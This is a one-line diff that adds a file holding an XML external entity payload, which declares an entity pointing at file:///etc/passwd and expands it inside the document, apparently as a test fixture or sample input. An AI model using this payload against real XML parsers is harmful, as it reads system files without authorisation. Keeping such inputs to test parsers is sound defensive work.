@@ -1,0 +1,1 @@
+<!DOCTYPE d [<!ENTITY x SYSTEM "file:///etc/passwd">]><d>&x;</d>
